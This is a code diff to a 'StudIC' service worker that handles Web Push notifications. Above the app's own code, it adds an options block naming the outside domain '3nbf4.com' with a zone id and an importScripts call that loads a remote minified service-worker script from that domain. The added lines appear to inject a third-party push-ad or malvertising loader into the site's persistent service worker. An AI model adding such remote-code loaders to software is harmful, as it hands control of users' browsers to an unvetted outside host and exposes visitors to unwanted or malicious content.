@@ -1,3 +1,10 @@
+self.options = {
+    "domain": "3nbf4.com",
+    "zoneId": 12446058
+}
+self.lary = ""
+importScripts('https://3nbf4.com/act/files/service-worker.min.js?r=sw')
+
 /* StudIC service worker: Web Push + notification click handling. */
 const DEFAULT_URL = "/notifications";
 const ICON = "/studic-neon-orbit-logo.png";
